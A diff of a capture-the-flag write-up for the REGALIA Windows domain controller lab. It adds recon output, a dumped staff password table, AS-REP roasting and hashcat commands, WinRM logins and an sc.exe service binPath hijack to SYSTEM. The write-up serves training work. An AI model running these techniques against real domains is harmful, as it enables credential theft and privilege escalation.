@@ -1,6 +1,23 @@
 ## The box
 
-REGALIA is a medium Windows domain controller running a PHP staff portal on IIS. The chain is a SQL injection in the login form, plaintext service passwords in the portal database, an AS-REP roastable account on the competition build, and a Windows service hijack for SYSTEM.
+REGALIA is a medium Windows domain controller running a PHP staff portal on IIS. The chain is a SQL injection in the login form, plaintext service passwords in the portal database, an AS-REP roastable account on the competition build, and a Windows service hijack for SYSTEM. 50 points, both flags.
+
+## Recon
+
+```bash
+$ nmap -Pn -p- --min-rate 2000 -T4 10.10.112.28
+PORT     STATE SERVICE
+53/tcp   open  domain
+80/tcp   open  http
+88/tcp   open  kerberos-sec
+135/tcp  open  msrpc
+139/tcp  open  netbios-ssn
+389/tcp  open  ldap
+445/tcp  open  microsoft-ds
+464/tcp  open  kpasswd5
+5985/tcp open  wsman
+9389/tcp open  adws
+```
 
 ## The portal and the login injection
 
@@ -13,7 +30,20 @@ HTTP/1.1 302 Found
 
 ![the staff portal login with the SQLi payload](images/regalia/login_filled.png)
 
-The dashboard renders the staff table, and the underlying database stores staff passwords in plain text. The registry clerk account goes straight to WinRM:
+Authenticated as the portal administrator. The dashboard renders the staff table, and the underlying database stores staff passwords in plain text. The portal seed file carries the comment that the password column syncs nightly from AD by the SSO bridge, which makes the staff table a live password store:
+
+```bash
+s.hamilton   Portal Administrator   <60 char token>
+e.finch      Registry Clerk         F1nch@Regal2024!
+r.valentine  Registrar              V@lent1neRegal
+j.pope       Archives Officer       P0pe!Archive24
+```
+
+![the staff dashboard behind the SQLi bypass](images/regalia/dashboard_bypassed.png)
+
+## Foothold as e.finch
+
+e.finch is a member of Remote Management Users, so that password goes straight to WinRM:
 
 ```bash
 $ nxc winrm 10.10.112.28 -u e.finch -p 'F1nch@Regal2024!'
@@ -22,28 +52,42 @@ $ nxc winrm 10.10.112.28 -u e.finch -p 'F1nch@Regal2024!' -X 'type C:\Users\e.fi
 nestcon{user_cb94060a7d6b74ec}
 ```
 
-![the staff dashboard behind the SQLi bypass](images/regalia/dashboard_bypassed.png)
+User flag down. As e.finch everything local is locked down hard, no SCM rights, no tasks, no impersonate. The one writable corner is C:\RoyalRegistry and its RegistryBackup$ SMB share.
 
-## The service account, password reuse
+## The service account, two ways
 
-During the competition run svc_registrar had kerberos preauth disabled, so we roasted it and cracked the hash. On the replay build the preauth flag is gone, but the box hands you the password anyway. The portal seed file carries the comment that the password column syncs nightly from AD by the SSO bridge, so the staff table is a live password store, and svc_registrar reuses j.pope's portal password:
+The account that matters is svc_registrar. During the competition run it had kerberos preauth disabled, so we roasted it and cracked the hash with rockyou plus the dive rule:
+
+```bash
+$ impacket-GetNPUsers regalia.ulfr/svc_registrar -no-pass -dc-ip 10.10.112.28
+$krb5asrep$23$svc_registrar@REGALIA.ULFR:...
+$ hashcat -m 18200 asrep.hash rockyou.txt -r dive.rule
+Registr@r2024
+```
+
+On the replay build the preauth flag is gone and that crack is dead, but the box hands you the password anyway: svc_registrar reuses j.pope's portal password:
 
 ```bash
 $ nxc smb 10.10.112.28 -u svc_registrar -p 'P0pe!Archive24'
 SMB 10.10.112.28 445 DC01 [+] regalia.ulfr\svc_registrar:P0pe!Archive24
 ```
 
+Same account, same lane, one less crack. It is also a Remote Management Users member, so the password goes straight into WinRM.
+
 ## SYSTEM by hijacking RoyalSyncSvc
 
 svc_registrar can not do much on the box either, except one thing that matters. It has change configuration rights on the RoyalSyncSvc service. That service runs as SYSTEM, and its binary path can be rewritten by a service account with those rights:
 
 ```bash
-$ sc.exe qc RoyalSyncSvc
-BINARY_PATH_NAME   : C:\Windows\System32\timeout.exe /t 86400 /nobreak
+$ nxc winrm 10.10.112.28 -u svc_registrar -p 'P0pe!Archive24' -X 'sc.exe qc RoyalSyncSvc'
+SERVICE_NAME: RoyalSyncSvc
+START_TYPE   : 3  DEMAND_START
+BINARY_PATH_NAME : C:\Windows\System32\timeout.exe /t 86400 /nobreak
 SERVICE_START_NAME : LocalSystem
-$ sc.exe config RoyalSyncSvc binPath= "cmd.exe /c copy /Y C:\Users\Administrator\Desktop\root.txt C:\RoyalRegistry\backup\rootflag.txt"
+$ nxc winrm 10.10.112.28 -u svc_registrar -p 'P0pe!Archive24' -X \
+  'sc.exe config RoyalSyncSvc binPath= "cmd.exe /c copy /Y C:\Users\Administrator\Desktop\root.txt C:\RoyalRegistry\backup\rootflag.txt"'
 [SC] ChangeServiceConfig SUCCESS
-$ sc.exe start RoyalSyncSvc
+$ nxc winrm 10.10.112.28 -u svc_registrar -p 'P0pe!Archive24' -X 'sc.exe start RoyalSyncSvc'
 [SC] StartService FAILED 1053:
 ```
 
@@ -52,8 +96,22 @@ The 1053 is cosmetic: cmd exits without a service dispatcher, the copy already r
 ```bash
 $ smbclient //10.10.112.28/RegistryBackup$ -U 'REGALIA\e.finch%F1nch@Regal2024!' -c 'get rootflag.txt'
 nestcon{root_a3aadabdbeb29d1f}
+$ nxc winrm 10.10.112.28 -u svc_registrar -p 'P0pe!Archive24' -X \
+  'sc.exe config RoyalSyncSvc binPath= "C:\Windows\System32\timeout.exe /t 86400 /nobreak"'
+[SC] ChangeServiceConfig SUCCESS
 ```
 
 ![the service hijack and the SYSTEM copy of the root flag](images/regalia/t3_root.png)
 
-Two traps on this box are worth writing down. The nightly crown archive sync story hands you svc_crown credentials that do authenticate against the domain, but the sync job itself never runs, so waiting for it is wasted time. And the flag injection script in C:\Ulfr resets e.finch's password and restores the service binary path after a hijack, so clean up after yourself if you want the box to behave on the next run.
+## Flags and the traps
+
+```bash
+user  nestcon{user_cb94060a7d6b74ec}
+root  nestcon{root_a3aadabdbeb29d1f}
+```
+
+Two traps on this box are worth writing down. The nightly crown archive sync story hands you svc_crown credentials that do authenticate against the domain, but the sync job itself never runs, waiting for it is wasted time. And the flag injection script in C:\Ulfr resets e.finch's password, restores the service binary path after a hijack, and scrubs shadow credential keys on every spawn, so clean up after yourself if you want the box to behave on the next run.
+
+## Custom PoCs used in this writeup
+
+- [poc/regalia/README.md](poc/regalia/README.md)
